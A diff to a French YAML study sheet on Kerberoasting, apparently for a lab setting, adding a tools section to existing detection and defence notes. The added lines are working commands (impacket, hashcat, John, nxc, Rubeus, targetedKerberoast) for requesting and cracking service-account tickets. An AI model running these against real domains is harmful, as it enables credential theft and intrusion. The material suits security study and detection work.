@@ -49,3 +49,10 @@ sections:
       - "**4769 en rafale** : nombre de SPN distincts demandés par un utilisateur, bien supérieur à son habitude."
       - "**RC4 forcé** : `Options` à 0x40810010 et etype 0x17 pour un service qui a une clé AES — signature typique de Rubeus `kerberoast`."
       - "**Parade** : mots de passe de service longs (25+ caractères) et aléatoires, comptes gMSA, désactivation de RC4."
+  - titre: Outils
+    points:
+      - "`impacket-GetUserSPNs domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 -request -outputfile kerberoast.txt` — format hashcat par défaut ; `-target-domain domaine-parent.lab` pour un domaine voisin, `-no-rc4` pour ne garder que l'AES, `-request-user svc-web` pour un seul compte."
+      - "`hashcat -m 13100 kerberoast.txt wordlist.txt -r rules/best64.rule` (RC4) ; `-m 19700` pour AES-128 et `-m 19800` pour AES-256 ; `john --format=krb5tgs --wordlist=wordlist.txt kerberoast.txt` côté John."
+      - "`nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --kerberoast kerberoast.txt` — même collecte en une commande, avec les noms de comptes en commentaire."
+
+      - "Côté Windows : `Rubeus.exe kerberoast /outfile:hashes.txt /rc4opsec /ldaps` (`/tgtdeleg` pour le TGT de la session sans élévation, `/spn:cifs/srv01.domaine.lab` pour un SPN précis) ; ciblé sans droit particulier : `targetedKerberoast.py -d domaine.lab -u utilisateur -p motdepasse --request-user cible` (pose un SPN, demande, retire)."
